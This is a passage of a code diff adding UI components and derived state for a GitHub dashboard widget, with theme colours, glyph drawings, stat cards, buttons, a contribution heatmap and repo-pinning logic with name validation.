+  let uiBg = hudAmber ? #060405 : hudPaper ? #f2ece0 : background
+  let uiCard = hudAmber ? #0b0607 : hudPaper ? #fdf9f0 : surface
+  let uiCard2 = hudAmber ? #150c0a : hudPaper ? #f4ecdc : alpha(foreground, 0.04)
+  let uiFg = hudAmber ? #f4e8dc : hudPaper ? #1b1512 : foreground
+  let uiMuted = hudAmber ? #a08f82 : hudPaper ? #6b5d50 : muted
+  let uiLine = hudAmber ? #3a2318 : hudPaper ? #c9b89e : border
+  let uiAccent = hudAmber ? #f08724 : hudPaper ? #b83e07 : accent
+  let uiYes = hudAmber ? #5ee39b : hudPaper ? #0b7a58 : green
+  let uiNo = hudAmber ? #e5484d : hudPaper ? #b21c15 : red
+  let uiMaybe = hudAmber ? #f0b23a : hudPaper ? #8b5a00 : yellow
+  let uiBlue = hudAmber ? #7aa2f7 : hudPaper ? #2457a6 : blue
+  let uiMagenta = hudAmber ? #b58cff : hudPaper ? #6f42c1 : magenta
+  let uiCyan = hudAmber ? #64d8ff : hudPaper ? #0b6f88 : cyan
+  let uiOrange = hudAmber ? #ff8b5c : hudPaper ? #b8531d : orange
+  let themeLabel = hudAmber ? str.themeAmber : hudPaper ? str.themePaper : str.themeStd
+
+  // ---------- derived data ----------
+  let nowTs = demo ? DEMO_NOW : (now ?? 0)
+  let D = demo ? demoDash : (dash ?? {})
+  let loggedIn = demo || (dash != null && dash.auth == true && (dash.login ?? "") != "")
+  let authError = D.error ?? ""
+  let ghMissing = contains(lower(authError), "not installed")
+  let scopesHint = any(D.errors ?? [], e => contains(lower(e), "scope") || contains(lower(e), "not accessible") || contains(lower(e), "forbidden"))
+  let W = demo ? demoWatch : (watchData ?? {})
+  let allW = W.repos ?? []
+  let repos = allW.filter(r => any(watch, w => lower(w) == lower(r.repo)))
+  let wLoaded = (W.ts ?? 0) > 0
+  let watchErr = W.ok == false ? (W.error ?? "") : (wLoaded && len(repos) == 0 ? (W.error ?? "") : "")
+  let watchPartial = watchErr == "" && wLoaded && len(watch) > 0 && len(repos) < len(watch)
+  let watchEmptyBusy = len(watch) > 0 && len(repos) == 0 && watchErr == "" && !wLoaded
+  let watchWarn = watchPartial ? (len(W.errors ?? []) > 0 ? str.watchPartial + " " + join(W.errors ?? [], "; ") : str.watchPartial) : ""
+  let demoDetailHit = demo && detailKind == "pr" && detailRepo == "octodeck/lab" && detailNum == 14
+  let demoIssueHit = demo && detailKind == "issue" && detailRepo == "octodeck/lab" && detailNum == 12
+  let detailMatch = detailData != null && detailData.kind == detailKind && detailData.repo == detailRepo && detailData.number == detailNum
+  let detailDataFresh = demoDetailHit || demoIssueHit || detailMatch
+  let DD = demoDetailHit ? demoDetail : demoIssueHit ? demoIssue : detailDataFresh ? detailData : {}
+  let DI = DD.item ?? {}
+  let dFiles = DD.files ?? []
+  let dCommits = DD.commits ?? []
+  let dChecks = DD.checks ?? []
+  let dThreads = DD.threads ?? []
+  let dUnresolved = len(dThreads.filter(t => t.resolved != true))
+  let detailErr = DD.ok == false ? (DD.error ?? str.error) : ""
+  let detailOpen = detailKind != "" && detailRepo != "" && detailNum > 0
+  let detailClosed = (DI.state ?? "") == "closed" || DI.merged == true
+  let RD = demo && lower(selRepo) == "octodeck/lab" ? demoRepo : (repoData ?? {})
+  let hasRD = selRepo != "" && RD != null && lower(RD.repo ?? "") == lower(selRepo) && (RD.ts ?? 0) > 0
+  let R = hasRD && RD.info != null ? RD.info : {}
+  let rIssues = hasRD ? (RD.issues ?? []) : []
+  let rPrs = hasRD ? (RD.prs ?? []) : []
+  let rReleases = hasRD ? (RD.releases ?? []) : []
+  let rRuns = hasRD ? (RD.runs ?? []) : []
+  let repoErr = hasRD && RD.ok == false ? (RD.error ?? "") : ""
+  let repoBusy = selRepo != "" && !hasRD
+  let rIssueCount = hasRD && RD.counts != null ? (RD.counts.issues ?? len(rIssues)) : len(rIssues)
+  let rPrCount = hasRD && RD.counts != null ? (RD.counts.prs ?? len(rPrs)) : len(rPrs)
+  let notifs = D.notifications ?? []
+  let reviews = D.reviews ?? []
+  let prs = D.prs ?? []
+  let issues = D.issues ?? []
+  let contrib = D.contributions ?? {}
+  let weeks = contrib.weeks ?? []
+  let languages = D.languages ?? []
+  let topRepos = D.topRepos ?? []
+  let unreadCount = notifs.length
+  let dataErrs = D.errors ?? []
+  let rate = D.rateLimit ?? null
+  let searchOut = repoSearch != null && repoSearch.ok ? (repoSearch.out ?? {}) : {}
+  let hits = (searchOut.items ?? []).map(it => { repo: it.full_name ?? "", desc: it.description ?? "", stars: it.stargazers_count ?? 0, lang: it.language ?? "", url: it.html_url ?? "" })
+  let searchDone = repoSearch != null
+  let searchErr = repoSearch == null ? "" : !repoSearch.ok ? (repoSearch.out.message ?? "GitHub search failed (${repoSearch.code ?? 0})") : ""
+  let searchBusy = searchQ != "" && repoSearch == null
+  let repoQ = lower(trim(q))
+  let shownRepos = repoQ == "" ? repos : repos.filter(r => contains(lower((r.repo ?? "") + " " + (r.desc ?? "")), repoQ))
+  let screenTitle = detailOpen ? "#${detailNum}" : confirm != "" ? str.titleConfirm : sheet == "comment" ? str.titleComment : sheet == "review" ? (ctxMode == "approve" ? str.titleApprove : str.titleRequest) : sheet == "issue" ? str.titleIssue : sheet == "release" ? str.titleRelease : sheet == "repo" ? str.titleRepo : sheet == "bio" ? str.titleBio : sheet == "status" ? str.titleStatus : selRepo != "" ? last(split(selRepo, "/")) : tab == "deck" ? str.titleDeck : tab == "inbox" ? str.titleInbox : tab == "repos" ? str.titleRepos : tab == "you" ? str.titleYou : str.titleSettings
+  let loginHandle = "@" + (D.login ?? "")
+  let userName = (D.name ?? "") != "" ? D.name : (D.login ?? "")
+  let subview = detailOpen || confirm != "" || sheet != "" || selRepo != ""
+  let updatedBit = D.stale == true ? " · " + str.cached : ""
+  let rateBit = rate != null ? " · ${rate.remaining ?? 0}/${rate.limit ?? 5000}" : ""
+  let headerSub = !loggedIn ? "github.com" : detailOpen ? detailRepo : confirm != "" ? str.confirmNote : (sheet == "comment" || sheet == "review") ? "${ctxRepo}#${ctxNum}" : (sheet == "issue" || sheet == "release") ? selRepo : (sheet == "bio" || sheet == "status") ? loginHandle : sheet == "repo" ? str.titleRepo : selRepo != "" ? selRepo : (loginHandle + updatedBit + rateBit)
+
+  let tileCompact = (tileWidth ?? 400) < 290 || (tileHeight ?? 200) < 142
+  let tileRepoLimit = (tileHeight ?? 200) >= 210 ? 4 : 2
+  let tileSync = !demo && dash == null
+  let tileStatus = tileSync ? str.tileSyncing : !loggedIn ? str.tileNoLink : D.stale == true ? str.tileCache : str.tileLive
+  let tileStatusTint = tileSync ? uiAccent : !loggedIn ? uiMuted : D.stale == true ? uiMaybe : uiYes
+  let canBack = detailOpen || confirm != "" || sheet != "" || selRepo != "" || tab != "deck"
+
+  component HudGrid() {
+    Canvas {
+      fill: true
+      for i in range(1, 15) {
+        line(i * 32, 0, i * 32, height, stroke: alpha(uiAccent, 0.055), width: 1)
+      }
+      for i in range(1, 33) {
+        line(0, i * 32, width, i * 32, stroke: alpha(uiAccent, 0.04), width: 1)
+      }
+    }
+  }
+
+  component HazardStripe(animated = false) {
+    Canvas {
+      fill: width
+      height: 3
+      let step = 7
+      let shift = animated ? (time * 16) % (step * 2) : 0
+      rect(0, 0, width, height, fill: alpha(uiAccent, 0.12))
+      for i in range(floor(width / step) + 5) {
+        if i % 2 == 0 {
+          let x = i * step - step * 2 + shift
+          path([[x, height], [x + 3, 0], [x + 5.5, 0], [x + 2.5, height]], closed: true, fill: alpha(uiAccent, 0.9))
+        }
+      }
+    }
+  }
+
+  component Chip(caption, tint = uiAccent, chosen = false, tall = 25) {
+    Text {
+      text: caption
+      height: tall
+      fill: width
+      padding: [4, 3]
+      align: center
+      radius: 2 * corners
+      background: chosen ? alpha(tint, 0.16) : uiCard
+      border: 1
+      borderColor: alpha(tint, chosen ? 0.75 : 0.38)
+      font: mono
+      fontSize: 9
+      bold: true
+      letterSpacing: 0.4
+      color: tint
+      animate background: tween(220ms, "out")
+      animate color: tween(180ms, "out")
+      maxLines: 1
+    }
+  }
+
+  component SectionHead(titleText, detailText = "", tint = uiAccent, size = 10) {
+    Row {
+      gap: 5
+      align: center
+      Box { width: 2; height: size + 1; background: tint }
+      Text { text: titleText; weight: 1; font: mono; fontSize: size; bold: true; color: tint; letterSpacing: 0.5; maxLines: 1 }
+      if detailText != "" {
+        Text { text: detailText; font: mono; fontSize: 8; color: uiMuted; letterSpacing: 0.4; maxLines: 1 }
+      }
+    }
+  }
+
+  component ThemeButton(w = 62, tall = 25) {
+    Box {
+      width: w
+      scale: pressKey == "theme" ? 0.9 : 1
+      animate scale: spring(0.42, 540)
+      onPress: pressKey = "theme"
+      onRelease: { if pressKey == "theme" { pressKey = "" } }
+      onTap: { pressKey = ""; haptic("light"); hudTheme = (hudTheme + 1) % 3 }
+      Chip { caption: themeLabel; tint: uiMuted; tall: tall }
+    }
+  }
+
+  component TileStat(label, value, tint, go, isect = "", compact = false) {
+    Column {
+      weight: 1
+      gap: 0
+      padding: compact ? [3, 2] : [3, 3]
+      background: uiCard
+      border: 1
+      borderColor: alpha(tint, 0.42)
+      radius: 2 * corners
+      scale: pressKey == ("tstat:" + go) ? 0.92 : 1
+      animate scale: spring(0.4, 560)
+      animate background: tween(180ms, "out")
+      onPress: pressKey = "tstat:" + go
+      onRelease: { if pressKey == ("tstat:" + go) { pressKey = "" } }
+      onTap: {
+        pressKey = ""
+        if go == "inbox" { tab = "inbox"; isect = "notif" }
+        else if go == "reviews" { tab = "inbox"; isect = "reviews" }
+        else if go == "mine" { tab = "inbox"; isect = "mine" }
+        else { tab = go }
+        selRepo = ""
+        q = ""
+        haptic("light")
+        screen()
+      }
+      Text { text: value; font: mono; fontSize: compact ? 15 : 17; bold: true; color: tint; maxLines: 1 }
+      Text { text: upper(label); font: mono; fontSize: compact ? 6.5 : 7.5; color: uiMuted; letterSpacing: 0.4; maxLines: 1 }
+    }
+  }
+
+  component TileRepoRow(r, idx) {
+    let ci = r.ci ?? ""
+    let ciTint = ci == "success" ? uiYes : (ci == "failure" || ci == "error") ? uiNo : (ci == "" || ci == "none") ? uiMuted : uiMaybe
+    Row {
+      fill: width
+      gap: 5
+      align: center
+      padding: [1, 3]
+      background: uiCard
+      border: 1
+      borderColor: alpha(uiAccent, 0.20)
+      radius: 2 * corners
+      scale: pressKey == ("trepo:" + (r.repo ?? idx)) ? 0.94 : 1
+      animate scale: spring(0.4, 560)
+      animate background: tween(180ms, "out")
+      onPress: pressKey = "trepo:" + (r.repo ?? idx)
+      onRelease: { if pressKey == ("trepo:" + (r.repo ?? idx)) { pressKey = "" } }
+      onTap: { pressKey = ""; selRepo = r.repo ?? ""; rsec = "overview"; tab = "repos"; q = ""; haptic("light"); screen() }
+      Text { text: idx; font: mono; fontSize: 7; color: uiMuted; maxLines: 1 }
+      Text { text: r.repo ?? ""; font: mono; fontSize: 8.5; bold: true; color: uiFg; weight: 1; maxLines: 1 }
+      if (r.lang ?? "") != "" { Text { text: r.lang; font: mono; fontSize: 7; color: uiMuted; maxLines: 1 } }
+      Text { text: "★${fmtNum(r.stars ?? 0, {compact: true})}"; font: mono; fontSize: 7; color: uiMuted; maxLines: 1 }
+      Box { width: 6; height: 6; radius: 3; background: ciTint }
+    }
+  }
+
+  component Glyph(kind, size = 20, tint = uiFg, on = false, spin = 0) {
+    Canvas {
+      width: size; height: size
+      rotation: spin
+      let k = size / 24
+      let lw = 2 * k
+      scale(k, k, 0, 0) {
+        if kind == "home" {
+          path([[3,11],[12,4],[21,11]], stroke: tint, width: lw, cap: round)
+          path([[5.5,10.5],[5.5,20],[18.5,20],[18.5,10.5]], stroke: tint, width: lw, cap: round)
+          line(10, 20, 10, 15.5, stroke: tint, width: lw, cap: round)
+        }
+        if kind == "inbox" {
+          path([[3,13],[7,5.5],[17,5.5],[21,13],[21,19.5],[3,19.5]], closed: true, stroke: tint, width: lw, cap: round)
+          path([[3,13],[8,13],[10,16],[14,16],[16,13],[21,13]], stroke: tint, width: lw, cap: round)
+        }
+        if kind == "repo" {
+          rect(4, 3, 16, 18, stroke: tint, width: lw, radius: 2.5)
+          line(8.5, 3, 8.5, 21, stroke: tint, width: lw)
+          line(11.5, 8, 17, 8, stroke: tint, width: lw, cap: round)
+          line(11.5, 12, 17, 12, stroke: tint, width: lw, cap: round)
+        }
+        if kind == "user" {
+          circle(12, 8, 4, stroke: tint, width: lw)
+          path([[4,21],[5,17.5],[8,14.5],[16,14.5],[19,17.5],[20,21]], stroke: tint, width: lw, cap: round)
+        }
+        if kind == "navDeck" {
+          let f = on ? tint : alpha(tint, 0.16)
+          for r in range(2) {
+            for c in range(2) {
+              rect(3 + c * 10, 3 + r * 10, 8, 8, fill: f, stroke: tint, width: lw, radius: 2)
+            }
+          }
+        }
+        if kind == "navInbox" {
+          let f = on ? tint : alpha(tint, 0.15)
+          path([[5.8,16.2],[7,13.2],[7,10],[8.4,6.6],[12,5],[15.6,6.6],[17,10],[17,13.2],[18.2,16.2]], closed: true, fill: f, stroke: tint, width: lw, cap: round)
+          line(4.4, 17.2, 19.6, 17.2, stroke: tint, width: lw + k * 0.5, cap: round)
+          path([[9.8,19.6],[12,21.4],[14.2,19.6]], stroke: tint, width: lw + k * 0.2, cap: round)
+        }
+        if kind == "navRepo" {
+          let f = on ? tint : alpha(tint, 0.18)
+          line(6, 6.5, 6, 17.5, stroke: tint, width: lw + k * 0.3, cap: round)
+          path([[18,9.2],[18,12.4],[14.8,16.6],[11,18.2],[6.8,18.2]], stroke: tint, width: lw + k * 0.2, cap: round)
+          circle(6, 4.6, 2.9, fill: f, stroke: tint, width: lw)
+          circle(6, 19.4, 2.9, fill: f, stroke: tint, width: lw)
+          circle(18, 6.6, 2.9, fill: f, stroke: tint, width: lw)
+        }
+        if kind == "navYou" {
+          let f = on ? tint : alpha(tint, 0.15)
+          circle(12, 8, 4.3, fill: f, stroke: tint, width: lw)
+          path([[4.2,20.8],[5.3,17.3],[8.4,14.8],[15.6,14.8],[18.7,17.3],[19.8,20.8]], closed: true, fill: f, stroke: tint, width: lw, cap: round)
+        }
+        if kind == "gear" {
+          circle(12, 12, 3.4, stroke: tint, width: lw)
+          circle(12, 12, 7.5, stroke: tint, width: lw)
+          for i in range(8) {
+            rotate(i * 45, 12, 12) { line(12, 2.3, 12, 5, stroke: tint, width: lw, cap: round) }
+          }
+        }
+        if kind == "refresh" {
+          arc(12, 12, 8, -55, 275, stroke: tint, width: lw, cap: round)
+          path([[15,2.8],[19.6,5.8],[14.6,8.8]], stroke: tint, width: lw, cap: round)
+        }
+        if kind == "bell" {
+          path([[6,17],[7,13.5],[7,10],[8.5,6.6],[12,5],[15.5,6.6],[17,10],[17,13.5],[18,17]], closed: true, stroke: tint, width: lw, cap: round)
+          line(5, 17.5, 19, 17.5, stroke: tint, width: lw, cap: round)
+          path([[10,20],[12,21.4],[14,20]], stroke: tint, width: lw, cap: round)
+        }
+        if kind == "pr" {
+          circle(6, 5.5, 2.2, fill: tint)
+          circle(6, 18.5, 2.2, fill: tint)
+          circle(18, 18.5, 2.2, fill: tint)
+          line(6, 8, 6, 16, stroke: tint, width: lw, cap: round)
+          path([[16, 18.5],[16, 13],[12, 9],[8.5, 9],[8.5, 7]], stroke: tint, width: lw, cap: round)
+          line(6, 5.5, 8.5, 5.5, stroke: tint, width: lw, cap: round)
+        }
+        if kind == "issue" {
+          circle(12, 12, 9, stroke: tint, width: lw)
+          circle(12, 12, 2.4, fill: tint)
+        }
+        if kind == "star" {
+          path([[12,3],[14.8,8.8],[21.2,9.7],[16.6,14.2],[17.7,20.6],[12,17.5],[6.3,20.6],[7.4,14.2],[2.8,9.7],[9.2,8.8]], closed: true, fill: on ? tint : uiBg, stroke: tint, width: lw, cap: round)
+        }
+        if kind == "comment" {
+          path([[4,5],[20,5],[20,15],[10.5,15],[6,20],[6,15],[4,15]], closed: true, stroke: tint, width: lw, cap: round)
+          line(8, 9, 16, 9, stroke: tint, width: lw, cap: round)
+          line(8, 12, 13, 12, stroke: tint, width: lw, cap: round)
+        }
+        if kind == "tag" {
+          path([[3,3],[11,3],[21,13],[13,21],[3,11]], closed: true, stroke: tint, width: lw, cap: round)
+          circle(8, 8, 1.8, fill: tint)
+        }
+        if kind == "search" {
+          circle(10.5, 10.5, 6.2, stroke: tint, width: lw)
+          line(15.2, 15.2, 21, 21, stroke: tint, width: lw, cap: round)
+        }
+        if kind == "check" {
+          path([[5,12.5],[10,17.5],[19,7]], stroke: tint, width: lw + k * 0.5, cap: round)
+        }
+        if kind == "x" {
+          line(6, 6, 18, 18, stroke: tint, width: lw, cap: round)
+          line(18, 6, 6, 18, stroke: tint, width: lw, cap: round)
+        }
+        if kind == "back" {
+          path([[15,5],[8,12],[15,19]], stroke: tint, width: lw, cap: round)
+        }
+        if kind == "chevron" {
+          path([[9,5],[16,12],[9,19]], stroke: tint, width: lw, cap: round)
+        }
+        if kind == "external" {
+          path([[13,5],[19,5],[19,11]], stroke: tint, width: lw, cap: round)
+          line(19, 5, 10, 14, stroke: tint, width: lw, cap: round)
+          path([[8,7],[5,7],[5,19],[17,19],[17,16]], stroke: tint, width: lw, cap: round)
+        }
+        if kind == "plus" {
+          line(12, 5, 12, 19, stroke: tint, width: lw, cap: round)
+          line(5, 12, 19, 12, stroke: tint, width: lw, cap: round)
+        }
+        if kind == "edit" {
+          path([[4,20],[5.2,14.5],[15,4.7],[19.3,9],[9.5,18.8],[4,20]], closed: true, stroke: tint, width: lw, cap: round)
+          line(13, 6.7, 17.3, 11, stroke: tint, width: lw, cap: round)
+        }
+        if kind == "copy" {
+          rect(8, 8, 12, 12, stroke: tint, width: lw, radius: 2)
+          path([[16,8],[16,5],[5,5],[5,16],[8,16]], stroke: tint, width: lw, cap: round)
+        }
+        if kind == "lock" {
+          rect(5, 11, 14, 10, stroke: tint, width: lw, radius: 2)
+          path([[8,11],[8,7.5],[10,5],[14,5],[16,7.5],[16,11]], stroke: tint, width: lw, cap: round)
+        }
+        if kind == "terminal" {
+          rect(3, 5, 18, 14, stroke: tint, width: lw, radius: 2)
+          path([[7,9.5],[10,12],[7,14.5]], stroke: tint, width: lw, cap: round)
+          line(12.5, 15, 17, 15, stroke: tint, width: lw, cap: round)
+        }
+        if kind == "logo" {
+          rect(3, 7, 13, 14, fill: alpha(tint, 0.35), radius: 2.6)
+          rect(8, 3, 13, 14, fill: tint, radius: 2.6)
+          line(11, 8, 18, 8, stroke: uiBg, width: lw, cap: round)
+          line(11, 12, 16, 12, stroke: uiBg, width: lw, cap: round)
+        }
+      }
+    }
+  }
+
+  component BackButton() {
+    Box {
+      width: 32; height: 32
+      radius: 2 * corners
+      background: alpha(uiAccent, 0.10)
+      border: 1
+      borderColor: alpha(uiAccent, 0.36)
+      align: center
+      scale: pressKey == "back" ? 0.86 : 1
+      animate scale: spring(0.42, 540)
+      onPress: pressKey = "back"
+      onRelease: { if pressKey == "back" { pressKey = "" } }
+      onTap: {
+        pressKey = ""
+        haptic("light")
+        if confirm != "" {
+          confirm = ""
+          confirmLabel = ""
+        } else if sheet != "" {
+          sheet = ""
+          draft = ""
+          draft2 = ""
+          draft3 = ""
+          ctxThread = ""
+          warn = ""
+        } else if detailOpen {
+          detailKind = ""
+          detailRepo = ""
+          detailNum = 0
+          dtab = "overview"
+          dfile = ""
+          ctxThread = ""
+        } else if selRepo != "" {
+          selRepo = ""
+          rsec = "overview"
+        } else {
+          tab = "deck"
+          q = ""
+        }
+      }
+      Glyph { kind: "back"; size: 15; tint: uiAccent }
+    }
+  }
+
+  component Pill(text, tint = uiMuted, solid = false, pulse = false) {
+    if text != "" {
+      Text { text: text; font: mono; fontSize: 8; bold: true; letterSpacing: 0.3; padding: [5, 2]; radius: 2 * corners; background: solid ? tint : alpha(tint, 0.14); border: 1; borderColor: alpha(tint, 0.4); color: solid ? uiBg : tint; opacity: pulse ? 0.62 + 0.38 * (0.5 + 0.5 * sin(time * 4.4)) : 1; animate background: tween(180ms, "out"); animate color: tween(160ms, "out"); maxLines: 1 }
+    }
+  }
+
+  component Avatar(name, src = "", size = 36) {
+    Box {
+      width: size; height: size
+      clip: true
+      radius: size / 2
+      background: alpha(uiAccent, 0.18)
+      align: center
+      if (src ?? "") != "" {
+        Image { src: src; width: size; height: size; fit: cover }
+      } else {
+        Text { text: str.initial(name); fontSize: size * 0.4; bold: true; color: uiAccent }
+      }
+    }
+  }
+
+  component Heat(weeks) {
+    Box {
+      fill: width
+      height: 78
+      Canvas {
+        fill: width
+        height: 78
+        let cols = len(weeks)
+        let gap = 2
+        let cell = cols > 0 ? min(min(11, (width - gap * (cols - 1)) / cols), (height - gap * 6) / 7) : 0
+        let totalW = cols * cell + max(cols - 1, 0) * gap
+        let totalH = 7 * cell + 6 * gap
+        let x0 = max(0, (width - totalW) / 2)
+        let y0 = max(0, (height - totalH) / 2)
+        for ci in range(cols) {
+          let col = weeks[ci] ?? []
+          for ri in range(7) {
+            let c = (col[ri] ?? {}).c ?? 0
+            let base = c == 1 ? 0.30 : c <= 2 ? 0.50 : c <= 4 ? 0.72 : 0.90
+            let tint = c <= 0 ? alpha(uiFg, 0.09) : alpha(uiYes, base)
+            rect(x0 + ci * (cell + gap), y0 + ri * (cell + gap), cell, cell, fill: tint, radius: max(1, 2 * corners))
+          }
+        }
+      }
+      Box {
+        fill: width
+        height: 78
+        background: linear(((time * 0.2) % 1.3) - 0.15, 0, ((time * 0.2) % 1.3) + 0.05, 0, [alpha(uiYes, 0), alpha(uiYes, 0.18), alpha(uiYes, 0)])
+      }
+    }
+  }
+
+  component StatCard(label, value, tint = uiFg, go = "deck") {
+    let pk = "stat:" + go
+    let glow = 0.5 + 0.5 * sin(time * 2.2)
+    Column {
+      gap: 1
+      padding: [8, 6]
+      background: mix(uiCard, tint, 0.03 + 0.05 * glow)
+      border: 1
+      borderColor: alpha(tint, 0.42)
+      radius: 4 * corners
+      scale: pressKey == pk ? 0.92 : 1
+      animate scale: spring(0.4, 560)
+      onPress: pressKey = pk
+      onRelease: { if pressKey == pk { pressKey = "" } }
+      onTap: {
+        pressKey = ""
+        if go == "inbox" { tab = "inbox"; isect = "notif" }
+        else if go == "reviews" { tab = "inbox"; isect = "reviews" }
+        else if go == "mine" { tab = "inbox"; isect = "mine" }
+        else { tab = go }
+        haptic("light")
+      }
+      Text { text: value; font: mono; fontSize: 24; bold: true; color: tint; maxLines: 1 }
+      Text { text: upper(label); font: mono; fontSize: 8; color: uiMuted; letterSpacing: 0.5; maxLines: 1 }
+    }
+  }
+
+  component ActionBtn(label, verb, arg = "", kind = "soft", tint = uiAccent, disabled = false) {
+    let pk = "ab:" + verb + ":" + arg
+    Text {
+      text: upper(label)
+      font: mono
+      fontSize: 9
+      bold: true
+      letterSpacing: 0.4
+      maxLines: 1
+      padding: [9, 5]
+      radius: 2 * corners
+      background: kind == "solid" ? tint : kind == "soft" ? alpha(tint, disabled ? 0.06 : 0.12) : alpha(uiFg, 0.03)
+      border: 1
+      borderColor: kind == "ghost" ? uiLine : alpha(tint, disabled ? 0.2 : 0.5)
+      opacity: disabled ? 0.45 : 1
+      color: kind == "solid" ? uiBg : kind == "soft" ? tint : uiFg
+      scale: pressKey == pk ? 0.92 : 1
+      animate scale: spring(0.4, 560)
+      animate background: tween(180ms, "out")
+      animate color: tween(160ms, "out")
+      onPress: { if !disabled { pressKey = pk } }
+      onRelease: { if pressKey == pk { pressKey = "" } }
+      onTap: { if !disabled { pressKey = ""; act = verb + ":" + arg; haptic("light") } }
+    }
+  }
+
+  component ConfirmBtn(label, verb, arg, ask, kind = "soft", tint = uiAccent) {
+    let pk = "cb:" + verb + ":" + arg
+    Text {
+      text: upper(label)
+      font: mono
+      fontSize: 9
+      bold: true
+      letterSpacing: 0.4
+      maxLines: 1
+      padding: [9, 5]
+      radius: 2 * corners
+      background: kind == "solid" ? tint : alpha(tint, 0.12)
+      border: 1
+      borderColor: kind == "solid" ? alpha(tint, 0.8) : alpha(tint, 0.5)
+      color: kind == "solid" ? uiBg : tint
+      scale: pressKey == pk ? 0.92 : 1
+      animate scale: spring(0.4, 560)
+      animate background: tween(180ms, "out")
+      animate color: tween(160ms, "out")
+      onPress: pressKey = pk
+      onRelease: { if pressKey == pk { pressKey = "" } }
+      onTap: { pressKey = ""; warn = ""; out = ""; outLabel = ""; confirm = verb + ":" + arg; confirmLabel = ask; haptic("light") }
+    }
+  }
+
+  component Ago(ts) {
+    Text { text: str.rel(ts, nowTs, fmtTime(ts ?? 0, "d MMM")); font: mono; fontSize: 9; color: uiMuted; maxLines: 1 }
+  }
+
+  component Empty(kind, title, hint = "") {
+    Column {
+      fill: width
+      align: center
+      gap: 6
+      padding: [24, 14]
+      Glyph { kind: kind; size: 28; tint: uiMuted }
+      Text { text: title; font: mono; fontSize: 11; bold: true; letterSpacing: 0.5; align: center; maxLines: 2; color: uiFg }
+      if hint != "" { Text { text: hint; fontSize: 11; color: uiMuted; align: center; maxLines: 3 } }
+    }
+  }
+
+  component Notice(text, tint = uiMaybe, glyphKind = "bell") {
+    let spinning = glyphKind == "spinner"
+    Row {
+      fill: width
+      gap: 8
+      align: center
+      padding: [9, 7]
+      radius: 2 * corners
+      background: alpha(tint, 0.09)
+      border: 1
+      borderColor: alpha(tint, 0.34)
+      Glyph { kind: spinning ? "refresh" : glyphKind; size: 15; tint: tint; spin: spinning ? time * 300 : 0 }
+      Text { text: text; fontSize: 11; color: uiFg; weight: 1; maxLines: 4 }
+    }
+  }
+
+  component RepoCard(r) {
+    Column {
+      gap: 6
+      padding: 12
+      background: uiCard
+      border: 1
+      borderColor: uiLine
+      radius: 4 * corners
+      onTap: { selRepo = r.repo ?? ""; rsec = "overview"; tab = "repos"; q = ""; haptic("light") }
+      Row {
+        gap: 6
+        align: center
+        Text { text: r.repo ?? ""; font: mono; fontSize: 11; bold: true; letterSpacing: 0.5; maxLines: 1; weight: 1; color: uiFg }
+        if r.private == true { Pill { text: str.private; tint: uiMuted } }
+        if r.archived == true { Pill { text: str.archived; tint: uiMaybe } }
+      }
+      if (r.desc ?? "") != "" { Text { text: r.desc; fontSize: 11; color: uiMuted; maxLines: 2 } }
+      Row {
+        gap: 8
+        align: center
+        if (r.lang ?? "") != "" { Text { text: r.lang; fontSize: 10; color: uiMuted; maxLines: 1 } }
+        Text { text: "★ ${fmtNum(r.stars ?? 0, {compact: true})}"; fontSize: 10; color: uiMuted; maxLines: 1 }
+        if (r.ci ?? "") != "" && (r.ci ?? "") != "none" {
+          Text { text: str.ciLabel(r.ci ?? ""); fontSize: 10; bold: true; color: (r.ci ?? "") == "success" ? uiYes : ((r.ci ?? "") == "failure" || (r.ci ?? "") == "error") ? uiNo : uiMaybe; maxLines: 1 }
+        }
+        if (r.pushedTs ?? 0) > 0 { Ago { ts: r.pushedTs } }
+      }
+      Row {
+        gap: 10
+        align: center
+        Text { text: "${r.issues ?? 0} ${str.issuesTab}"; fontSize: 10; color: uiMuted }
+        Text { text: "${r.prs ?? 0} ${str.prsTab}"; fontSize: 10; color: uiMuted }
+        if r.release != null && (r.release.tag ?? "") != "" {
+          Text { text: r.release.tag; fontSize: 10; color: uiMuted; maxLines: 1 }
+        }
+      }
+    }
+  }
+
+  component HitCard(h) {
+    let on = any(watch, w => lower(w) == lower(h.repo))
+    let okRepo = match(h.repo, "^[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+$") != null && !contains(h.repo, "..")
+    Column {
+      gap: 4
+      padding: 12
+      background: uiCard
+      border: 1
+      borderColor: on ? uiAccent : uiLine
+      radius: 4 * corners
+      onTap: {
+        if on {
+          watch = watch.filter(w => lower(w) != lower(h.repo)); out = str.repoUnpinned; outLabel = str.done; warn = ""; haptic("light"); refresh()
+        } else if !okRepo {
+          warn = str.invalidRepo; haptic("light")
+        } else if len(watch) >= 12 {
+          warn = str.watchFull; haptic("light")
+        } else {
+          watch = watch + [h.repo]; out = str.repoPinned; outLabel = str.done; warn = ""; haptic("light"); refresh()
+        }
+      }
+      Row {
+        gap: 8
+        align: center
+        Text { text: h.repo; font: mono; fontSize: 11; bold: true; letterSpacing: 0.5; maxLines: 1; weight: 1; color: uiFg }
+        Pill { text: on ? str.pinned : str.pin; tint: on ? uiAccent : uiMuted; solid: on }
+      }
+      if h.desc != "" { Text { text: h.desc; fontSize: 11; color: uiMuted; maxLines: 2 } }
+      Text { text: "${h.lang != "" ? h.lang + " · " : ""}★ ${fmtNum(h.stars ?? 0, {compact: true})}"; fontSize: 10; color: uiMuted; maxLines: 1 }
+    }
+  }
+
+  component InboxTab(label, id) {
+    let pk = "it:" + id
+    Text {
+      text: label
+      font: mono
+      fontSize: 9
+      bold: true
+      letterSpacing: 0.3
+      align: center
+      maxLines: 1
+      padding: [7, 5]
+      radius: 2 * corners
+      background: isect == id ? alpha(uiAccent, 0.14) : uiCard
+      border: 1
+      borderColor: isect == id ? alpha(uiAccent, 0.5) : uiLine
+      color: isect == id ? uiAccent : uiMuted
+      scale: isect == id ? 1.04 : (pressKey == pk ? 0.93 : 1)
+      animate scale: spring(0.42, 500)
+      animate background: tween(200ms, "out")
+      animate color: tween(180ms, "out")
+      onPress: pressKey = pk
+      onRelease: { if pressKey == pk { pressKey = "" } }
+      onTap: { pressKey = ""; isect = id; haptic("light") }
+    }
+  }
+
+  component RepoTab(label, id) {
+    let pk = "rt:" + id
+    Text {
+      text: label
+      font: mono
+      fontSize: 9
+      bold: true
+      letterSpacing: 0.3
+      align: center
+      maxLines: 1
+      padding: [7, 5]
+      radius: 2 * corners
+      background: rsec == id ? alpha(uiAccent, 0.14) : uiCard
+      border: 1
+      borderColor: rsec == id ? alpha(uiAccent, 0.5) : uiLine
